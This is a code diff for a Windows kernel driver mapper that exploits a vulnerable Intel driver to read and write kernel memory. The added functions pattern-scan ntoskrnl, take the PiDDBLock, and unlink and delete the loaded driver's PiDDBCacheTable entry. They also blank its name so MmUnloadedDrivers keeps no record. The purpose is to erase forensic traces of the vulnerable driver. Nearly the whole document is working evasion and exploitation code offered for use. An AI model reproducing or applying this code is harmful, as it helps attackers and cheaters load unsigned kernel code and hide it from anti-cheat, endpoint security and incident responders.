@@ -9,6 +9,8 @@
 #include <string>
 #include <filesystem>
 #include <cstddef>
+#include <memory>
+#include <cstring>
 
 #pragma comment(lib, "ntdll.lib")
 
@@ -361,214 +363,268 @@ bool MmFreeIndependentPages(uint64_t address, uint32_t size) {
     return NT_SUCCESS(st);
 }
 
-uint64_t kernel_symbol_va(const char* name) {
-    return 0;
-}
-
-// Resolve the address of a global in ntoskrnl by scanning for a RIP-relative
-// reference pattern. Returns the address of the global variable itself (not the
-// value it holds). Tries each pattern in turn; returns 0 if none match / the
-// resolved address is out of range.
-static uint64_t ResolveNtoskrnlGlobal(const char* patterns[][2], int count) {
-    if (!ntoskrnlAddr) return 0;
-    ULONG ntSize = (ULONG)kdmUtils::GetKernelModuleSize("ntoskrnl.exe");
-    if (!ntSize) ntSize = 0x1000000; // fallback
-
-    for (int p = 0; p < count; p++) {
-        const char* mask = patterns[p][0];
-        const char* maskstr = patterns[p][1];
-        // scan the whole ntoskrnl image
-        uint64_t hit = FindPatternAtKernel(ntoskrnlAddr, ntSize, mask, maskstr);
-        if (!hit) continue;
-
-        // The pattern must contain a 4-byte RIP-relative displacement at offset
-        // given by the caller convention: we look for the first ?? group. We
-        // assume the displacement sits at hit+3 (mov/lea xxx, [rip+disp] form)
-        // which is the common layout for the patterns used below.
-        LONG disp = 0;
-        if (!ReadMemory(hit + 3, &disp, sizeof(disp))) continue;
-        uint64_t global = hit + 7 + (int64_t)disp;
-        if (global < ntoskrnlAddr || global >= ntoskrnlAddr + ntSize) continue;
-        return global;
-    }
-    return 0;
-}
-
 bool ClearMmUnloadedDrivers() {
-    if (!ntoskrnlAddr) { kdmLog(L"[-] ClearMmUnloadedDrivers: no ntoskrnl"); return false; }
+    ULONG buffer_size = 0;
+    void* buffer = nullptr;
 
-    // Patterns that reference the MmUnloadedDrivers global (a pointer to a
-    // 50-entry UNLOADED_DRIVER array). Each: mov rax/qword ptr [rip+disp32]
-    // followed by code that consumes the pointer; disp lives at offset 3..6.
-    const char* pats[][2] = {
-        { "\x48\x8B\x05\x00\x00\x00\x00", "xxx????" },
-        { "\x4C\x8B\x05\x00\x00\x00\x00", "xxx????" },
-        { "\x48\x8B\x0D\x00\x00\x00\x00", "xxx????" },
-    };
-    uint64_t globalAddr = ResolveNtoskrnlGlobal(pats, 3);
-    if (!globalAddr) { kdmLog(L"[-] ClearMmUnloadedDrivers: global not found"); return false; }
+    NTSTATUS status = nt::NtQuerySystemInformation(nt::SystemExtendedHandleInformation, buffer, buffer_size, &buffer_size);
 
-    uint64_t arr = 0;
-    if (!ReadMemory(globalAddr, &arr, sizeof(arr)) || !arr) {
-        kdmLog(L"[-] ClearMmUnloadedDrivers: array ptr null");
+    while (status == STATUS_INFO_LENGTH_MISMATCH) {
+        if (buffer != nullptr) VirtualFree(buffer, 0, MEM_RELEASE);
+        buffer = VirtualAlloc(nullptr, buffer_size, MEM_RESERVE | MEM_COMMIT, PAGE_READWRITE);
+        status = nt::NtQuerySystemInformation(nt::SystemExtendedHandleInformation, buffer, buffer_size, &buffer_size);
+    }
+
+    if (!NT_SUCCESS(status) || buffer == nullptr) {
+        if (buffer != nullptr) VirtualFree(buffer, 0, MEM_RELEASE);
+        kdmLog(L"[-] ClearMmUnloadedDrivers: NtQuerySystemInformation failed");
         return false;
     }
 
-    std::wstring drvName = GetDriverNameW();
-    std::wstring imageName = drvName + L".sys";
+    uint64_t object = 0;
+    auto system_handle_information = static_cast<nt::PSYSTEM_HANDLE_INFORMATION_EX>(buffer);
 
-    auto leafMatches = [&](const wchar_t* buf, uint16_t lenBytes) -> bool {
-        if (!buf || lenBytes < 6) return false;
-        size_t chars = lenBytes / sizeof(wchar_t);
-        // find last backslash
-        size_t start = 0;
-        for (size_t i = 0; i < chars; i++) if (buf[i] == L'\\' || buf[i] == L'/') start = i + 1;
-        // compare case-insensitively up to imageName length, allowing trailing .sys
-        size_t k = 0;
-        while (k < imageName.size() && start + k < chars) {
-            wchar_t w = buf[start + k];
-            wchar_t a = imageName[k];
-            if (w >= L'A' && w <= L'Z') w = (wchar_t)(w + 32);
-            if (a >= L'A' && a <= L'Z') a = (wchar_t)(a + 32);
-            if (w != a) return false;
-            k++;
+    for (ULONG i = 0; i < system_handle_information->HandleCount; ++i) {
+        const nt::SYSTEM_HANDLE current_system_handle = system_handle_information->Handles[i];
+        if (current_system_handle.UniqueProcessId != static_cast<ULONG_PTR>(GetCurrentProcessId())) continue;
+        if (current_system_handle.HandleValue == reinterpret_cast<ULONG_PTR>(hDevice)) {
+            object = reinterpret_cast<uint64_t>(current_system_handle.Object);
+            break;
         }
-        if (k < imageName.size()) return false;
-        // trailing must be end or dot
-        if (start + k < chars && buf[start + k] != L'.') return false;
-        return true;
-    };
+    }
 
-    auto scrubArray = [&](uint64_t a) {
-        for (int i = 0; i < 50; i++) {
-            uint16_t nameLen = 0, nameMax = 0;
-            uint64_t nameBuf = 0;
-            ReadMemory(a + (uint64_t)i * 0x28 + 0, &nameLen, 2);
-            ReadMemory(a + (uint64_t)i * 0x28 + 2, &nameMax, 2);
-            ReadMemory(a + (uint64_t)i * 0x28 + 8, &nameBuf, 8);
-            if (!nameBuf || nameLen < 6 || nameLen > 0x400 || nameMax < nameLen || nameMax > 0x400) continue;
+    VirtualFree(buffer, 0, MEM_RELEASE);
 
-            std::vector<wchar_t> nameBuf2(nameLen / sizeof(wchar_t) + 1, 0);
-            if (!ReadMemory(nameBuf, nameBuf2.data(), nameLen)) continue;
-            if (!leafMatches(nameBuf2.data(), nameLen)) continue;
+    if (!object) {
+        kdmLog(L"[-] ClearMmUnloadedDrivers: handle not found");
+        return false;
+    }
 
-            // zero the entry
-            uint16_t zero16 = 0;
-            uint64_t zero64 = 0;
-            LARGE_INTEGER zeroTime{}; zeroTime.QuadPart = 0;
-            WriteMemory(a + (uint64_t)i * 0x28 + 0, &zero16, 2);
-            WriteMemory(a + (uint64_t)i * 0x28 + 2, &zero16, 2);
-            WriteMemory(a + (uint64_t)i * 0x28 + 8, &zero64, 8);
-            WriteMemory(a + (uint64_t)i * 0x28 + 16, &zero64, 8);
-            WriteMemory(a + (uint64_t)i * 0x28 + 24, &zero64, 8);
-            WriteMemory(a + (uint64_t)i * 0x28 + 32, &zeroTime, 8);
-            kdmLog(L"[+] ClearMmUnloadedDrivers: scrubbed entry " << i);
-        }
-    };
+    uint64_t device_object = 0;
+    if (!ReadMemory(object + 0x8, &device_object, sizeof(device_object)) || !device_object) {
+        kdmLog(L"[-] ClearMmUnloadedDrivers: failed to read device_object");
+        return false;
+    }
 
-    scrubArray(arr);
-    // some builds store a pointer to the array at arr[0]
-    uint64_t deref = 0;
-    ReadMemory(arr, &deref, sizeof(deref));
-    if (deref && deref != arr) scrubArray(deref);
+    uint64_t driver_object = 0;
+    if (!ReadMemory(device_object + 0x8, &driver_object, sizeof(driver_object)) || !driver_object) {
+        kdmLog(L"[-] ClearMmUnloadedDrivers: failed to read driver_object");
+        return false;
+    }
 
-    kdmLog(L"[+] ClearMmUnloadedDrivers done");
+    uint64_t driver_section = 0;
+    if (!ReadMemory(driver_object + 0x28, &driver_section, sizeof(driver_section)) || !driver_section) {
+        kdmLog(L"[-] ClearMmUnloadedDrivers: failed to read driver_section");
+        return false;
+    }
+
+    UNICODE_STRING us_driver_base_dll_name = { 0 };
+    if (!ReadMemory(driver_section + 0x58, &us_driver_base_dll_name, sizeof(us_driver_base_dll_name)) || us_driver_base_dll_name.Length == 0) {
+        kdmLog(L"[-] ClearMmUnloadedDrivers: failed to read driver name");
+        return false;
+    }
+
+    auto unloadedName = std::make_unique<wchar_t[]>((ULONG64)us_driver_base_dll_name.Length / 2ULL + 1ULL);
+    if (!ReadMemory((uintptr_t)us_driver_base_dll_name.Buffer, unloadedName.get(), us_driver_base_dll_name.Length)) {
+        kdmLog(L"[-] ClearMmUnloadedDrivers: failed to read driver name buffer");
+        return false;
+    }
+    unloadedName[us_driver_base_dll_name.Length / 2] = L'\0';
+
+    us_driver_base_dll_name.Length = 0; // MiRememberUnloadedDriver will check if the length > 0 to save the unloaded driver
+
+    if (!WriteMemory(driver_section + 0x58, &us_driver_base_dll_name, sizeof(us_driver_base_dll_name))) {
+        kdmLog(L"[-] ClearMmUnloadedDrivers: failed to write driver name length");
+        return false;
+    }
+
+    kdmLog(L"[+] MmUnloadedDrivers Cleaned: " << unloadedName.get());
     return true;
 }
 
-bool ClearPiDDBCacheTable() {
-    if (!ntoskrnlAddr) { kdmLog(L"[-] ClearPiDDBCacheTable: no ntoskrnl"); return false; }
+bool ExAcquireResourceExclusiveLite(PVOID Resource, BOOLEAN wait) {
+    if (!Resource) return false;
 
-    // Patterns that reference the PiDDBCacheTable global (an RTL_AVL_TABLE).
-    const char* pats[][2] = {
-        { "\x48\x8D\x0D\x00\x00\x00\x00", "xxx????" },
-        { "\x48\x8D\x05\x00\x00\x00\x00", "xxx????" },
-        { "\x4C\x8D\x05\x00\x00\x00\x00", "xxx????" },
-    };
-    uint64_t globalAddr = ResolveNtoskrnlGlobal(pats, 3);
-    if (!globalAddr) { kdmLog(L"[-] ClearPiDDBCacheTable: global not found"); return false; }
-
-    // globalAddr now points at the RTL_AVL_TABLE itself (lea case) OR at a
-    // pointer to it (mov case). Try reading as table; if BalancedRoot looks
-    // sane, treat as table; else dereference once.
-    nt::RTL_AVL_TABLE tbl{};
-    if (!ReadMemory(globalAddr, &tbl, sizeof(tbl))) { kdmLog(L"[-] ClearPiDDBCacheTable: read failed"); return false; }
-
-    uint64_t tableAddr = globalAddr;
-    // heuristic: if NumberGenericTableElements is huge, globalAddr is probably a
-    // pointer to the table rather than the table itself.
-    if (tbl.NumberGenericTableElements > 0x10000) {
-        uint64_t deref = 0;
-        if (ReadMemory(globalAddr, &deref, sizeof(deref)) && deref) {
-            tableAddr = deref;
-            if (!ReadMemory(tableAddr, &tbl, sizeof(tbl))) { kdmLog(L"[-] ClearPiDDBCacheTable: read2 failed"); return false; }
-        }
+    static uint64_t kernel_ExAcquireResourceExclusiveLite = GetKernelModuleExport(ntoskrnlAddr, "ExAcquireResourceExclusiveLite");
+    if (!kernel_ExAcquireResourceExclusiveLite) {
+        kdmLog(L"[!] Failed to find ExAcquireResourceExclusiveLite");
+        return false;
     }
 
-    std::wstring drvName = GetDriverNameW();
-    std::wstring imageName = drvName + L".sys";
+    NTSTATUS st = STATUS_SUCCESS;
+    BOOLEAN out = CallKernelFunction<BOOLEAN>(&st, kernel_ExAcquireResourceExclusiveLite, Resource, wait);
+    if (!NT_SUCCESS(st)) return false;
+    return out != FALSE;
+}
 
-    auto leafMatches = [&](const wchar_t* buf, uint16_t lenBytes) -> bool {
-        if (!buf || lenBytes < 6) return false;
-        size_t chars = lenBytes / sizeof(wchar_t);
-        size_t start = 0;
-        for (size_t i = 0; i < chars; i++) if (buf[i] == L'\\' || buf[i] == L'/') start = i + 1;
-        size_t k = 0;
-        while (k < imageName.size() && start + k < chars) {
-            wchar_t w = buf[start + k];
-            wchar_t a = imageName[k];
-            if (w >= L'A' && w <= L'Z') w = (wchar_t)(w + 32);
-            if (a >= L'A' && a <= L'Z') a = (wchar_t)(a + 32);
-            if (w != a) return false;
-            k++;
-        }
-        if (k < imageName.size()) return false;
-        if (start + k < chars && buf[start + k] != L'.') return false;
-        return true;
-    };
+bool ExReleaseResourceLite(PVOID Resource) {
+    if (!Resource) return false;
 
-    // Walk the AVL tree. Node layout: RTL_BALANCED_LINKS (0x18) followed by
-    // the PiDDBCacheEntry. BalancedRoot.Parent is the tree root (NULL if empty).
-    uint64_t root = (uint64_t)tbl.BalancedRoot.Parent;
-    // iterative DFS
-    std::vector<uint64_t> stack;
-    if (root) stack.push_back(root);
+    static uint64_t kernel_ExReleaseResourceLite = GetKernelModuleExport(ntoskrnlAddr, "ExReleaseResourceLite");
+    if (!kernel_ExReleaseResourceLite) {
+        kdmLog(L"[!] Failed to find ExReleaseResourceLite");
+        return false;
+    }
 
-    int scrubbed = 0;
-    while (!stack.empty()) {
-        uint64_t node = stack.back(); stack.pop_back();
-        if (!node) continue;
+    NTSTATUS st = STATUS_SUCCESS;
+    CallKernelFunction<void>(&st, kernel_ExReleaseResourceLite, Resource);
+    return NT_SUCCESS(st);
+}
 
-        // read links
-        RTL_BALANCED_LINKS links{};
-        if (!ReadMemory(node, &links, sizeof(links))) continue;
+bool RtlDeleteElementGenericTableAvl(PVOID Table, PVOID Buffer) {
+    if (!Table) return false;
 
-        // entry follows links
-        uint64_t entryAddr = node + sizeof(nt::RTL_BALANCED_LINKS);
-        nt::PiDDBCacheEntry entry{};
-        if (!ReadMemory(entryAddr, &entry, sizeof(entry))) continue;
+    static uint64_t kernel_RtlDeleteElementGenericTableAvl = GetKernelModuleExport(ntoskrnlAddr, "RtlDeleteElementGenericTableAvl");
+    if (!kernel_RtlDeleteElementGenericTableAvl) {
+        kdmLog(L"[!] Failed to find RtlDeleteElementGenericTableAvl");
+        return false;
+    }
 
-        if (entry.DriverName.Buffer && entry.DriverName.Length >= 6) {
-            std::vector<wchar_t> nameBuf(entry.DriverName.Length / sizeof(wchar_t) + 1, 0);
-            if (ReadMemory((uint64_t)entry.DriverName.Buffer, nameBuf.data(), entry.DriverName.Length)) {
-                if (leafMatches(nameBuf.data(), (uint16_t)entry.DriverName.Length)) {
-                    // zero the DriverName + timestamp/status
-                    UNICODE_STRING zeroUs{}; zeroUs.Length = 0; zeroUs.MaximumLength = 0; zeroUs.Buffer = nullptr;
-                    WriteMemory(entryAddr + offsetof(nt::PiDDBCacheEntry, DriverName), &zeroUs, sizeof(zeroUs));
-                    ULONG zeroU = 0; NTSTATUS zeroN = 0;
-                    WriteMemory(entryAddr + offsetof(nt::PiDDBCacheEntry, TimeDateStamp), &zeroU, sizeof(zeroU));
-                    WriteMemory(entryAddr + offsetof(nt::PiDDBCacheEntry, LoadStatus), &zeroN, sizeof(zeroN));
-                    scrubbed++;
-                    kdmLog(L"[+] ClearPiDDBCacheTable: scrubbed a node");
-                }
+    NTSTATUS st = STATUS_SUCCESS;
+    BOOLEAN out = CallKernelFunction<BOOLEAN>(&st, kernel_RtlDeleteElementGenericTableAvl, Table, Buffer);
+    if (!NT_SUCCESS(st)) return false;
+    return out != FALSE;
+}
+
+PVOID RtlLookupElementGenericTableAvl(nt::PRTL_AVL_TABLE Table, PVOID Buffer) {
+    if (!Table) return nullptr;
+
+    static uint64_t kernel_RtlLookupElementGenericTableAvl = GetKernelModuleExport(ntoskrnlAddr, "RtlLookupElementGenericTableAvl");
+    if (!kernel_RtlLookupElementGenericTableAvl) {
+        kdmLog(L"[!] Failed to find RtlLookupElementGenericTableAvl");
+        return nullptr;
+    }
+
+    NTSTATUS st = STATUS_SUCCESS;
+    PVOID out = CallKernelFunction<PVOID>(&st, kernel_RtlLookupElementGenericTableAvl, Table, Buffer);
+    if (!NT_SUCCESS(st)) return nullptr;
+    return out;
+}
+
+nt::PiDDBCacheEntry* LookupEntry(nt::PRTL_AVL_TABLE PiDDBCacheTable, ULONG timestamp, const wchar_t* name) {
+    nt::PiDDBCacheEntry localentry{};
+    localentry.TimeDateStamp = timestamp;
+    localentry.DriverName.Buffer = (PWSTR)name;
+    localentry.DriverName.Length = (USHORT)(wcslen(name) * 2);
+    localentry.DriverName.MaximumLength = localentry.DriverName.Length + 2;
+    return (nt::PiDDBCacheEntry*)RtlLookupElementGenericTableAvl(PiDDBCacheTable, (PVOID)&localentry);
+}
+
+bool ClearPiDDBCacheTable() {
+    auto PiDDBLockPtr = FindPatternInSectionAtKernel("PAGE", ntoskrnlAddr,
+        "\x8B\xD8\x85\xC0\x0F\x88\x00\x00\x00\x00\x65\x48\x8B\x04\x25\x00\x00\x00\x00\x66\xFF\x88\x00\x00\x00\x00\xB2\x01\x48\x8D\x0D\x00\x00\x00\x00\xE8\x00\x00\x00\x00\x4C\x8B\x00\x24",
+        "xxxxxx????xxxxx????xxx????xxxxx????x????xx?x"); // 8B D8 85 C0 0F 88 ? ? ? ? 65 48 8B 04 25 ? ? ? ? 66 FF 88 ? ? ? ? B2 01 48 8D 0D ? ? ? ? E8 ? ? ? ? 4C 8B ? 24
+    auto PiDDBCacheTablePtr = FindPatternInSectionAtKernel("PAGE", ntoskrnlAddr,
+        "\x66\x03\xD2\x48\x8D\x0D", "xxxxxx"); // 66 03 D2 48 8D 0D
+
+    if (PiDDBLockPtr == NULL) {
+        PiDDBLockPtr = FindPatternInSectionAtKernel("PAGE", ntoskrnlAddr,
+            "\x48\x8B\x0D\x00\x00\x00\x00\x48\x85\xC9\x0F\x85\x00\x00\x00\x00\x48\x8D\x0D\x00\x00\x00\x00\xE8\x00\x00\x00\x00\xE8",
+            "xxx????xxxxx????xxx????x????x"); // 48 8B 0D ? ? ? ? 48 85 C9 0F 85 ? ? ? ? 48 8D 0D ? ? ? ? E8 ? ? ? ? E8
+        if (PiDDBLockPtr == NULL) {
+            PiDDBLockPtr = FindPatternInSectionAtKernel("PAGE", ntoskrnlAddr,
+                "\x8B\xD8\x85\xC0\x0F\x88\x00\x00\x00\x00\x65\x48\x8B\x04\x25\x00\x00\x00\x00\x48\x8D\x0D\x00\x00\x00\x00\xB2\x01\x66\xFF\x88\x00\x00\x00\x00\x90\xE8\x00\x00\x00\x00\x4C\x8B\x00\x24",
+                "xxxxxx????xxxxx????xxx????xxxxx????xx????xx?x"); // 8B D8 85 C0 0F 88 ? ? ? ? 65 48 8B 04 25 ? ? ? ? 48 8D 0D ? ? ? ? B2 01 66 FF 88 ? ? ? ? 90 E8 ? ? ? ? 4C 8B ? 24
+            if (PiDDBLockPtr == NULL) {
+                kdmLog(L"[-] ClearPiDDBCacheTable: PiDDBLock not found");
+                return false;
+            }
+            else {
+                kdmLog(L"[+] PiDDBLock found with third pattern");
+                PiDDBLockPtr += 19; // third pattern offset
             }
         }
-
-        if (links.LeftChild) stack.push_back((uint64_t)links.LeftChild);
-        if (links.RightChild) stack.push_back((uint64_t)links.RightChild);
+        else {
+            kdmLog(L"[+] PiDDBLock found with second pattern");
+            PiDDBLockPtr += 16; // second pattern offset
+        }
+    }
+    else {
+        PiDDBLockPtr += 28; // first pattern offset
     }
 
-    kdmLog(L"[+] ClearPiDDBCacheTable done, scrubbed=" << scrubbed);
+    if (PiDDBCacheTablePtr == NULL) {
+        PiDDBCacheTablePtr = FindPatternInSectionAtKernel("PAGE", ntoskrnlAddr,
+            "\x48\x8B\xF9\x33\xC0\x48\x8D\x0D", "xxxxxxxx"); // 48 8B F9 33 C0 48 8D 0D
+        if (PiDDBCacheTablePtr == NULL) {
+            kdmLog(L"[-] ClearPiDDBCacheTable: PiDDBCacheTable not found");
+            return false;
+        }
+        else {
+            kdmLog(L"[+] PiDDBCacheTable found with second pattern");
+            PiDDBCacheTablePtr += 2; // second pattern offset
+        }
+    }
+
+    kdmLog(L"[+] PiDDBLock Ptr 0x" << std::hex << PiDDBLockPtr << std::endl);
+    kdmLog(L"[+] PiDDBCacheTable Ptr 0x" << std::hex << PiDDBCacheTablePtr << std::endl);
+
+    PVOID PiDDBLock = (PVOID)ResolveRelativeAddress((void*)PiDDBLockPtr, 3, 7);
+    nt::PRTL_AVL_TABLE PiDDBCacheTable = (nt::PRTL_AVL_TABLE)ResolveRelativeAddress((void*)PiDDBCacheTablePtr, 6, 10);
+
+    if (!ExAcquireResourceExclusiveLite(PiDDBLock, true)) {
+        kdmLog(L"[-] ClearPiDDBCacheTable: can't lock PiDDBLock");
+        return false;
+    }
+    kdmLog(L"[+] PiDDBLock Locked");
+
+    auto n = GetDriverNameW() + L".sys";
+
+    auto timestamp = portable_executable::GetNtHeaders((void*)intel_driver_resource::driver)->FileHeader.TimeDateStamp;
+
+    nt::PiDDBCacheEntry* pFoundEntry = LookupEntry(PiDDBCacheTable, timestamp, n.c_str());
+    if (pFoundEntry == nullptr) {
+        kdmLog(L"[-] ClearPiDDBCacheTable: not found in cache");
+        ExReleaseResourceLite(PiDDBLock);
+        return false;
+    }
+
+    // first, unlink from the list
+    PLIST_ENTRY prev;
+    if (!ReadMemory((uintptr_t)pFoundEntry + offsetof(nt::PiDDBCacheEntry, List.Blink), &prev, sizeof(_LIST_ENTRY*))) {
+        kdmLog(L"[-] ClearPiDDBCacheTable: can't get prev entry");
+        ExReleaseResourceLite(PiDDBLock);
+        return false;
+    }
+    PLIST_ENTRY next;
+    if (!ReadMemory((uintptr_t)pFoundEntry + offsetof(nt::PiDDBCacheEntry, List.Flink), &next, sizeof(_LIST_ENTRY*))) {
+        kdmLog(L"[-] ClearPiDDBCacheTable: can't get next entry");
+        ExReleaseResourceLite(PiDDBLock);
+        return false;
+    }
+
+    kdmLog(L"[+] Found Table Entry = 0x" << std::hex << (uintptr_t)pFoundEntry << std::endl);
+
+    if (!WriteMemory((uintptr_t)prev + offsetof(_LIST_ENTRY, Flink), &next, sizeof(_LIST_ENTRY*))) {
+        kdmLog(L"[-] ClearPiDDBCacheTable: can't set next entry");
+        ExReleaseResourceLite(PiDDBLock);
+        return false;
+    }
+    if (!WriteMemory((uintptr_t)next + offsetof(_LIST_ENTRY, Blink), &prev, sizeof(_LIST_ENTRY*))) {
+        kdmLog(L"[-] ClearPiDDBCacheTable: can't set prev entry");
+        ExReleaseResourceLite(PiDDBLock);
+        return false;
+    }
+
+    // then delete the element from the avl table
+    if (!RtlDeleteElementGenericTableAvl(PiDDBCacheTable, pFoundEntry)) {
+        kdmLog(L"[-] ClearPiDDBCacheTable: can't delete from PiDDBCacheTable");
+        ExReleaseResourceLite(PiDDBLock);
+        return false;
+    }
+
+    // decrement delete count
+    ULONG cacheDeleteCount = 0;
+    ReadMemory((uintptr_t)PiDDBCacheTable + offsetof(nt::RTL_AVL_TABLE, DeleteCount), &cacheDeleteCount, sizeof(ULONG));
+    if (cacheDeleteCount > 0) {
+        cacheDeleteCount--;
+        WriteMemory((uintptr_t)PiDDBCacheTable + offsetof(nt::RTL_AVL_TABLE, DeleteCount), &cacheDeleteCount, sizeof(ULONG));
+    }
+
+    // release the ddb resource lock
+    ExReleaseResourceLite(PiDDBLock);
+
+    kdmLog(L"[+] PiDDBCacheTable Cleaned");
     return true;
 }
 
@@ -763,8 +819,10 @@ NTSTATUS Load() {
         return STATUS_INVALID_IMAGE_FORMAT;
     }
 
-    ClearPiDDBCacheTable();
-    ClearMmUnloadedDrivers();
+    if (!ClearPiDDBCacheTable())
+        kdmLog(L"[!] ClearPiDDBCacheTable failed (continuing)");
+    if (!ClearMmUnloadedDrivers())
+        kdmLog(L"[!] ClearMmUnloadedDrivers failed (continuing)");
 
     kdmLog(L"[+] Vulnerable driver loaded and ready");
     return STATUS_SUCCESS;
